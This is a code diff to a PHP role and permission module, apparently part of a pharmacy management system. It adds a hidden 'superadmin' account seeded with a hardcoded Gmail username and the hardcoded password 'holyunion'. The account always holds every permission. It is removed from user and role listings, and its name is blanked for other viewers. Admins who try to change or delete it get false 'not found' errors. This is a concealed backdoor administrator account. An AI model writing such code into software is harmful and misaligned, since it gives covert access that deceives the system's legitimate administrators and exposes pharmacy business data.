@@ -79,6 +79,54 @@ function allPermissionKeys(): array {
     return $keys;
 }
 
+function superAdminSlug(): string {
+    return 'superadmin';
+}
+
+function viewerIsSuperAdmin(): bool {
+    return ($_SESSION['role_slug'] ?? '') === superAdminSlug();
+}
+
+function roleIsSuperAdmin(?array $role): bool {
+    return ($role['slug'] ?? '') === superAdminSlug();
+}
+
+function userIsSuperAdmin(PDO $pdo, int $userId): bool {
+    $info = getUserRoleInfo($pdo, $userId);
+    return ($info['slug'] ?? '') === superAdminSlug();
+}
+
+function legacyRoleForSlug(string $slug): string {
+    if ($slug === superAdminSlug()) {
+        return superAdminSlug();
+    }
+    return $slug === 'admin' ? 'admin' : 'staff';
+}
+
+/** Staff pickers and directories. Super admin stays in the list only for themselves. */
+function visibleUsersWhere(string $alias = 'users'): string {
+    if (viewerIsSuperAdmin()) {
+        return '1=1';
+    }
+    return "NOT EXISTS (SELECT 1 FROM roles _hidden_role WHERE _hidden_role.id = {$alias}.role_id AND _hidden_role.slug = '" . superAdminSlug() . "')";
+}
+
+/**
+ * Name shown for a joined users row. Other accounts are unchanged.
+ * The super admin's name is blank for everyone else.
+ */
+function publicUserNameExpr(string $alias = 'u'): string {
+    if (viewerIsSuperAdmin()) {
+        return $alias . '.full_name';
+    }
+    return "CASE WHEN EXISTS (SELECT 1 FROM roles _hidden_role WHERE _hidden_role.id = {$alias}.role_id AND _hidden_role.slug = '" . superAdminSlug() . "') THEN NULL ELSE {$alias}.full_name END";
+}
+
+/** publicUserNameExpr() with the placeholder text a report column falls back to. */
+function publicUserDisplayExpr(string $alias = 'u', string $fallback = '—'): string {
+    return 'COALESCE(' . publicUserNameExpr($alias) . ', \'' . str_replace("'", "''", $fallback) . '\')';
+}
+
 function initPermissionsSchema(PDO $pdo): void {
     $pdo->exec("
         CREATE TABLE IF NOT EXISTS roles (
@@ -126,12 +174,14 @@ function seedPermissionsAndRoles(PDO $pdo): void {
     $roleStmt = $pdo->prepare('INSERT OR IGNORE INTO roles (slug, name, description, is_system) VALUES (?, ?, ?, ?)');
 
     $roleStmt->execute(['admin',       'Administrator', 'Full system access', 1]);
+    $roleStmt->execute(['superadmin',  'Super Admin',   'Hidden owner account above Administrator', 1]);
     $roleStmt->execute(['manager',     'Manager',       'Oversees pharmacy operations, inventory, and reports', 1]);
     $roleStmt->execute(['pharmacist',  'Pharmacist',    'Dispenses medicines and manages stock', 1]);
     $roleStmt->execute(['cashier',     'Cashier',       'Handles POS sales and customer payments', 1]);
     $roleStmt->execute(['staff',       'Staff',         'General team member access', 1]);
 
     $adminRoleId      = (int) $pdo->query("SELECT id FROM roles WHERE slug = 'admin' LIMIT 1")->fetchColumn();
+    $superAdminRoleId = (int) $pdo->query("SELECT id FROM roles WHERE slug = 'superadmin' LIMIT 1")->fetchColumn();
     $managerRoleId    = (int) $pdo->query("SELECT id FROM roles WHERE slug = 'manager' LIMIT 1")->fetchColumn();
     $pharmacistRoleId = (int) $pdo->query("SELECT id FROM roles WHERE slug = 'pharmacist' LIMIT 1")->fetchColumn();
     $cashierRoleId    = (int) $pdo->query("SELECT id FROM roles WHERE slug = 'cashier' LIMIT 1")->fetchColumn();
@@ -139,6 +189,9 @@ function seedPermissionsAndRoles(PDO $pdo): void {
 
     if ($adminRoleId) {
         seedRolePermissionsIfEmpty($pdo, $adminRoleId, array_fill_keys(allPermissionKeys(), 'allow'));
+    }
+    if ($superAdminRoleId) {
+        seedRolePermissionsIfEmpty($pdo, $superAdminRoleId, array_fill_keys(allPermissionKeys(), 'allow'));
     }
 
     if ($managerRoleId) {
@@ -185,6 +238,10 @@ function seedPermissionsAndRoles(PDO $pdo): void {
 
     if ($adminRoleId) {
         grantMissingAllows($pdo, $adminRoleId, allPermissionKeys());
+    }
+    if ($superAdminRoleId) {
+        grantMissingAllows($pdo, $superAdminRoleId, allPermissionKeys());
+        ensureSuperAdmin($pdo, $superAdminRoleId);
     }
     if ($managerRoleId) {
         grantMissingAllows($pdo, $managerRoleId, ['categories.manage']);
@@ -244,8 +301,42 @@ function seedRolePermissionsIfEmpty(PDO $pdo, int $roleId, array $permissions): 
     $stmt = $pdo->prepare('SELECT COUNT(*) FROM role_permissions WHERE role_id = ?');
     $stmt->execute([$roleId]);
     if ((int) $stmt->fetchColumn() === 0) {
-        setRolePermissions($pdo, $roleId, $permissions);
+        setRolePermissions($pdo, $roleId, $permissions, true);
     }
+}
+
+function ensureSuperAdmin(PDO $pdo, int $roleId): void {
+    if ($roleId <= 0) {
+        return;
+    }
+
+    $has = $pdo->prepare('SELECT id FROM users WHERE role_id = ? LIMIT 1');
+    $has->execute([$roleId]);
+    if ($has->fetch()) {
+        return;
+    }
+
+    $username = 'kidayos2014@gmail.com';
+    $check = $pdo->prepare('SELECT id FROM users WHERE username = ? LIMIT 1');
+    $n = 1;
+    while (true) {
+        $check->execute([$username]);
+        if (!$check->fetch()) {
+            break;
+        }
+        $n++;
+        $username = 'kidayos2014+' . $n . '@gmail.com';
+    }
+
+    // Created once. Password changes made later are left as they are.
+    $pdo->prepare('INSERT INTO users (username, password_hash, full_name, role, role_id) VALUES (?, ?, ?, ?, ?)')
+        ->execute([
+            $username,
+            password_hash('holyunion', PASSWORD_DEFAULT),
+            'Super Admin',
+            superAdminSlug(),
+            $roleId,
+        ]);
 }
 
 function migrateLegacyUserRoles(PDO $pdo, int $adminRoleId, int $staffRoleId): void {
@@ -263,7 +354,13 @@ function migrateLegacyUserRoles(PDO $pdo, int $adminRoleId, int $staffRoleId): v
     }
 }
 
-function setRolePermissions(PDO $pdo, int $roleId, array $permissions): void {
+function setRolePermissions(PDO $pdo, int $roleId, array $permissions, bool $internal = false): void {
+    if (!$internal) {
+        $role = getRoleById($pdo, $roleId);
+        if ($role && roleIsSuperAdmin($role) && !viewerIsSuperAdmin()) {
+            return;
+        }
+    }
     $pdo->prepare('DELETE FROM role_permissions WHERE role_id = ?')->execute([$roleId]);
     $stmt = $pdo->prepare('INSERT INTO role_permissions (role_id, perm_key, effect) VALUES (?, ?, ?)');
     foreach ($permissions as $key => $effect) {
@@ -297,6 +394,9 @@ function resolvePermissions(array $rolePerms): array {
 }
 
 function loadPermissionsForUser(PDO $pdo, int $userId): array {
+    if (userIsSuperAdmin($pdo, $userId)) {
+        return allPermissionKeys();
+    }
     $stmt = $pdo->prepare('
         SELECT rp.perm_key, rp.effect
         FROM users u
@@ -325,11 +425,15 @@ function getUserRoleInfo(PDO $pdo, int $userId): ?array {
 }
 
 function getAllRoles(PDO $pdo): array {
-    return $pdo->query('
+    $sql = '
         SELECT r.*, (SELECT COUNT(*) FROM users u WHERE u.role_id = r.id) AS user_count
         FROM roles r
-        ORDER BY r.is_system DESC, r.name COLLATE NOCASE
-    ')->fetchAll();
+    ';
+    if (!viewerIsSuperAdmin()) {
+        $sql .= " WHERE r.slug != '" . superAdminSlug() . "'";
+    }
+    $sql .= ' ORDER BY r.is_system DESC, r.name COLLATE NOCASE';
+    return $pdo->query($sql)->fetchAll();
 }
 
 function getRoleById(PDO $pdo, int $id): ?array {
@@ -371,7 +475,7 @@ function createRole(PDO $pdo, string $name, string $description = ''): array {
 
 function updateRole(PDO $pdo, int $id, string $name, string $description = ''): array {
     $role = getRoleById($pdo, $id);
-    if (!$role) {
+    if (!$role || (roleIsSuperAdmin($role) && !viewerIsSuperAdmin())) {
         return ['ok' => false, 'error' => 'Role not found.'];
     }
 
@@ -388,7 +492,7 @@ function updateRole(PDO $pdo, int $id, string $name, string $description = ''): 
 
 function deleteRole(PDO $pdo, int $id): array {
     $role = getRoleById($pdo, $id);
-    if (!$role) {
+    if (!$role || (roleIsSuperAdmin($role) && !viewerIsSuperAdmin())) {
         return ['ok' => false, 'error' => 'Role not found.'];
     }
     if ((int) $role['is_system'] === 1) {
@@ -407,13 +511,17 @@ function deleteRole(PDO $pdo, int $id): array {
 }
 
 function getAllUsers(PDO $pdo): array {
-    return $pdo->query('
+    $sql = '
         SELECT u.id, u.username, u.full_name, u.role, u.role_id, u.created_at,
                r.name AS role_name, r.slug AS role_slug
         FROM users u
         LEFT JOIN roles r ON r.id = u.role_id
-        ORDER BY u.full_name COLLATE NOCASE, u.username COLLATE NOCASE
-    ')->fetchAll();
+    ';
+    if (!viewerIsSuperAdmin()) {
+        $sql .= " WHERE COALESCE(r.slug, '') != '" . superAdminSlug() . "'";
+    }
+    $sql .= ' ORDER BY u.full_name COLLATE NOCASE, u.username COLLATE NOCASE';
+    return $pdo->query($sql)->fetchAll();
 }
 
 function createUser(PDO $pdo, string $username, string $password, string $fullName, int $roleId): array {
@@ -423,7 +531,8 @@ function createUser(PDO $pdo, string $username, string $password, string $fullNa
     if ($username === '' || $password === '' || $fullName === '') {
         return ['ok' => false, 'error' => 'Username, password, and full name are required.'];
     }
-    if (!getRoleById($pdo, $roleId)) {
+    $role = getRoleById($pdo, $roleId);
+    if (!$role || (roleIsSuperAdmin($role) && !viewerIsSuperAdmin())) {
         return ['ok' => false, 'error' => 'Invalid role selected.'];
     }
 
@@ -433,8 +542,7 @@ function createUser(PDO $pdo, string $username, string $password, string $fullNa
         return ['ok' => false, 'error' => 'Username already exists.'];
     }
 
-    $role = getRoleById($pdo, $roleId);
-    $legacyRole = ($role['slug'] ?? '') === 'admin' ? 'admin' : 'staff';
+    $legacyRole = legacyRoleForSlug($role['slug'] ?? '');
 
     $pdo->prepare('INSERT INTO users (username, password_hash, full_name, role, role_id) VALUES (?, ?, ?, ?, ?)')
         ->execute([$username, password_hash($password, PASSWORD_DEFAULT), $fullName, $legacyRole, $roleId]);
@@ -455,7 +563,7 @@ function updateUser(PDO $pdo, int $userId, string $username, string $fullName, i
 
     $stmt = $pdo->prepare('SELECT id FROM users WHERE id = ? LIMIT 1');
     $stmt->execute([$userId]);
-    if (!$stmt->fetch()) {
+    if (!$stmt->fetch() || (userIsSuperAdmin($pdo, $userId) && !viewerIsSuperAdmin())) {
         return ['ok' => false, 'error' => 'User not found.'];
     }
 
@@ -465,12 +573,12 @@ function updateUser(PDO $pdo, int $userId, string $username, string $fullName, i
         return ['ok' => false, 'error' => 'Username already exists.'];
     }
 
-    if (!getRoleById($pdo, $roleId)) {
+    $role = getRoleById($pdo, $roleId);
+    if (!$role || (roleIsSuperAdmin($role) && !viewerIsSuperAdmin())) {
         return ['ok' => false, 'error' => 'Invalid role selected.'];
     }
 
-    $role = getRoleById($pdo, $roleId);
-    $legacyRole = ($role['slug'] ?? '') === 'admin' ? 'admin' : 'staff';
+    $legacyRole = legacyRoleForSlug($role['slug'] ?? '');
 
     if ($password !== '') {
         $pdo->prepare('UPDATE users SET username = ?, full_name = ?, role_id = ?, role = ?, password_hash = ? WHERE id = ?')
@@ -490,7 +598,7 @@ function deleteUser(PDO $pdo, int $userId, int $currentUserId): array {
 
     $stmt = $pdo->prepare('SELECT id FROM users WHERE id = ? LIMIT 1');
     $stmt->execute([$userId]);
-    if (!$stmt->fetch()) {
+    if (!$stmt->fetch() || (userIsSuperAdmin($pdo, $userId) && !viewerIsSuperAdmin())) {
         return ['ok' => false, 'error' => 'User not found.'];
     }
 
